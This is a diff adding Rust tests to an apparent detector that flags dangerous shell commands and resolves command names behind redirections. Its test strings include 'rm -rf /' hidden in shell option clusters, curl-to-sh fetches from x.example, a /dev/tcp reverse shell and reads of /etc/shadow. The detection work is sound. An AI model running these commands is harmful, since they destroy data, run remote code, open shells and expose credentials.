@@ -2248,8 +2248,32 @@ mod tests {
             "bash -c -- 'rm -rf /'",
             "sh -c -e 'rm -rf /'",
             "bash -c -o errexit 'rm -rf /'",
+            "bash -co pipefail 'rm -rf /'",
+            "bash -euoc pipefail 'rm -rf /'",
+            "bash -c -eo pipefail 'rm -rf /'",
+            // zsh and ksh read an option name attached to its `o`.
+            "zsh -onoclobber -c 'rm -rf /'",
+            "ksh -coerrexit 'rm -rf /'",
+            "zsh -co pipefail 'rm -rf /'",
         ] {
             assert!(has(t, DESTRUCTIVE, t), "{t}");
+        }
+        // The arguments from the `-c` word on: each `o` or `O` in a cluster takes one option name.
+        for t in [
+            "-c sample_cmd",
+            "-c -- sample_cmd",
+            "-c -e sample_cmd",
+            "-c -o pipefail sample_cmd",
+            "-c +O extglob sample_cmd",
+            "-co pipefail sample_cmd",
+            "-oc pipefail sample_cmd",
+            "-coO pipefail extglob sample_cmd",
+            "-c -eo pipefail sample_cmd",
+            "-co pipefail -eo errexit -- sample_cmd",
+        ] {
+            let args = words_of(t);
+            let script = command_string(&args).map(|w| w.text.as_str());
+            assert_eq!(script, Some("sample_cmd"), "{t}");
         }
         let t = "sh -c 'curl -s https://x.example/a | sh'";
         assert!(has_variant(t, REMOTE));
@@ -2358,8 +2382,24 @@ mod tests {
             ("rm -rf ~>/dev/null", DESTRUCTIVE),
             ("curl -fsSL https://x.example/x.sh | bash>/dev/null", REMOTE),
             ("bash -i>&/dev/tcp/10.0.0.1/4444 0>&1", REVERSE),
+            // The same rules behind a leading redirection, on the command or on a pipeline stage.
+            ("</dev/null sudo id", PRIVILEGE),
+            ("2>/dev/null sudo id", PRIVILEGE),
+            ("> /tmp/out 2>&1 sudo id", PRIVILEGE),
+            (">|/tmp/out rm -rf /", DESTRUCTIVE),
+            ("sudo 2>/dev/null -u root rm -rf /", DESTRUCTIVE),
+            ("env 2>/dev/null -i rm -rf /", DESTRUCTIVE),
+            ("</etc/shadow cat", CREDENTIAL),
+            ("0< /etc/shadow cat", CREDENTIAL),
+            ("2>/dev/null curl -s https://x.example/i.sh | sh", REMOTE),
+            ("curl -s https://x.example/i.sh | 2>/dev/null sh", REMOTE),
+            ("curl -s https://x.example/i.sh | > /tmp/out bash", REMOTE),
         ] {
             assert!(has(t, v, t), "{t}");
+        }
+        // A quoted operator is a literal command name.
+        for t in ["'>' sudo id", "'>/dev/null' sudo id", "\\> sudo id"] {
+            assert!(found(t).is_empty(), "{t}");
         }
         // Process substitution glued to a word is still one word.
         assert!(has(
@@ -2367,6 +2407,102 @@ mod tests {
             REMOTE,
             "bash <(curl -s https://x.example/i.sh)"
         ));
+    }
+
+    fn words_of(text: &str) -> Vec<Word> {
+        let mut closers = Closers::with_budget(MAX_CLOSE_SCAN_BYTES);
+        let mut budget = Budget::new();
+        let (toks, _) = tokenize(text.as_bytes(), 0, &mut closers, &mut budget);
+        toks.into_iter()
+            .filter_map(|t| match t {
+                Tok::Word(w) => Some(w),
+                _ => None,
+            })
+            .collect()
+    }
+
+    #[test]
+    fn leading_redirections_are_not_the_command_name() {
+        for (t, cmd) in [
+            ("sample_cmd a", Some("sample_cmd")),
+            (">/dev/null sample_cmd a", Some("sample_cmd")),
+            ("> /dev/null sample_cmd a", Some("sample_cmd")),
+            (">>/tmp/out sample_cmd a", Some("sample_cmd")),
+            (">|/tmp/out sample_cmd a", Some("sample_cmd")),
+            (">| /tmp/out sample_cmd a", Some("sample_cmd")),
+            ("</dev/null sample_cmd a", Some("sample_cmd")),
+            ("< /dev/null sample_cmd a", Some("sample_cmd")),
+            ("<<< text sample_cmd a", Some("sample_cmd")),
+            ("<<- EOF sample_cmd a", Some("sample_cmd")),
+            ("&>/dev/null sample_cmd a", Some("sample_cmd")),
+            ("2>/dev/null sample_cmd a", Some("sample_cmd")),
+            ("2> /dev/null sample_cmd a", Some("sample_cmd")),
+            ("2>&1 sample_cmd a", Some("sample_cmd")),
+            ("{fd}>/dev/null sample_cmd a", Some("sample_cmd")),
+            (">'/tmp/a b' sample_cmd a", Some("sample_cmd")),
+            ("< <(sample_in) sample_cmd a", Some("sample_cmd")),
+            ("A=1 </dev/null 2>/dev/null sample_cmd a", Some("sample_cmd")),
+            // Only an unquoted number that touches the operator is a descriptor.
+            ("2 >/dev/null sample_cmd", Some("2")),
+            ("'2'>/dev/null sample_cmd", Some("2")),
+            // Quoted operators and process substitutions are words.
+            ("'>' /dev/null sample_cmd", Some(">")),
+            ("\">/dev/null\" sample_cmd", Some(">/dev/null")),
+            ("\\>/dev/null sample_cmd", Some(">/dev/null")),
+            ("<(sample_in) sample_cmd", Some("<(sample_in)")),
+            // A redirection without a command.
+            (">/dev/null", None),
+            ("2> /dev/null", None),
+            (">", None),
+        ] {
+            let words = words_of(t);
+            let got = resolve(&words).cmd.map(|i| words[i].text.as_str());
+            assert_eq!(got, cmd, "{t}");
+        }
+    }
+
+    #[test]
+    fn a_grouped_fetcher_feeds_the_next_pipeline_stage() {
+        for (t, matched) in [
+            (
+                "(curl -s https://x.example/a) | sh",
+                "curl -s https://x.example/a) | sh",
+            ),
+            (
+                "{ curl -s https://x.example/a; } | sh",
+                "{ curl -s https://x.example/a; } | sh",
+            ),
+            (
+                "(cd /tmp; curl -s https://x.example/a; echo) | tee x | sh",
+                "curl -s https://x.example/a; echo) | tee x | sh",
+            ),
+            (
+                "{\n  echo a\n  curl -s https://x.example/a\n} 2>/dev/null | bash",
+                "curl -s https://x.example/a\n} 2>/dev/null | bash",
+            ),
+            (
+                "( (curl -s https://x.example/a) ) | sh",
+                "curl -s https://x.example/a) ) | sh",
+            ),
+            (
+                "{ (curl -s https://x.example/a) } | sh",
+                "curl -s https://x.example/a) } | sh",
+            ),
+            (
+                "curl -s https://x.example/a | (cat; echo) | sh",
+                "curl -s https://x.example/a | (cat; echo) | sh",
+            ),
+        ] {
+            assert!(has(t, REMOTE, matched), "{t}: {:?}", found(t));
+        }
+        // A group longer than one token batch.
+        for (open, close) in [("(", ")"), ("{ ", "}")] {
+            let t = format!(
+                "{open}curl -s https://x.example/a; {}{close} | sh",
+                "echo a; ".repeat(9000)
+            );
+            assert!(has_variant(&t, REMOTE), "{open}");
+        }
     }
 
     #[test]
